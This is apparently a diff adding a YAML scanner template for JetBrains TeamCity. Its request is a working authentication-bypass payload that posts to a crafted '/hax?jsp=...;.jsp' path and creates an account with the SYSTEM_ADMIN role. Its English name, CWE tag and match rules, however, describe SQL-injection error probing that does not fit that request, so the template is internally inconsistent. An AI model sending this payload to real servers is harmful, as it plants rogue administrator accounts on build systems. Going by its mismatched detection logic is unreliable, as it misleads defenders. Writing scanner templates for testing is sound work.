@@ -1,0 +1,90 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-1462
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: POST
+    Url: /hax?jsp=/app/rest/users;.jsp
+    Headers: |-
+      X-Tc-Csrf-Token: 7f39d5a7-949f-4296-b055-8a303c9dcbb7
+      Content-Type: application/json
+      X-Teamcity-Client: Experimental UI
+      X-Requested-With: XMLHttpRequest
+    PostData: '{"username": "dudesite", "password": "dudesite111", "email": "test111@qq.com", "roles": {"role": [{"roleId": "SYSTEM_ADMIN", "scope": "g"}]}}'
+    AdditionalParams: ""
+    Remark: 探测请求：注入向量触发数据库报错
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains_any
+    Content: |-
+      XPATH syntax error
+      You have an error in your SQL syntax
+      SQL syntax
+      MySQLSyntaxErrorException
+      com.mysql.jdbc.exceptions
+      MariaDB
+      Unclosed quotation mark
+      quoted string not properly terminated
+      Microsoft OLE DB Provider for SQL Server
+      ODBC SQL Server Driver
+      ORA-01756
+      ORA-00933
+      ORA-00936
+      java.sql.SQLException
+    Logic: ""
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 70
+Author: TestSecScan
+CweId: CWE-89
+CvssScore: "7.5"
+Fingerprint: ""
+Lang:
+  - java
+Tech:
+  - teamcity
+Tags:
+  - auth-bypass
+  - csrf
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: JetBrains TeamCity 身份验证绕过漏洞1
+    Description: |-
+      JetBrains TeamCity是一款由JetBrains开发的持续集成和持续交付(CI/CD)服务器。它提供了一个功能强大的平台，用于自动化构建、测试和部署软件项目。TeamCity旨在简化团队协作和软件交付流程，提高开发团队的效率和产品质量。JetBrains TeamCity在2023.11.4版本之前存在认证绕过漏洞，允许执行管理员操作。攻击者可以利用该漏洞绕过认证机制，直接执行管理员操作，可能导致系统受到未授权访问和恶意操作的威胁。
+      注入向量触发数据库报错，响应命中任一数据库错误特征即判定；只触发报错。
+      自定义错误页/统一异常处理会漏报；特征串误现于正常页面时可能误报，命中后建议复核。
+    Solution: 使用参数化查询/预编译语句；对输入做类型与格式校验；数据库账号最小权限；升级官方修复版本。
+    AffectedProducts: body="Log in to TeamCity"
+  en:
+    Name: JetBrains SQL Injection (Error Signature)
+    Description: |-
+      Injects a vector that triggers a database error; any database-error signature in the response confirms it. Error probing only.
+      Misses behind custom error pages or unified exception handling; review after a hit.
+    Solution: Use parameterized queries/prepared statements; validate input types; least-privilege DB accounts; upgrade to the official fixed version.
+    AffectedProducts: JetBrains
+PocType: yaml
+AddTime: 2026-09-29T00:00:00+08:00
+References: https://www.cnvd.org.cn/
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: ""
+Vip: 0
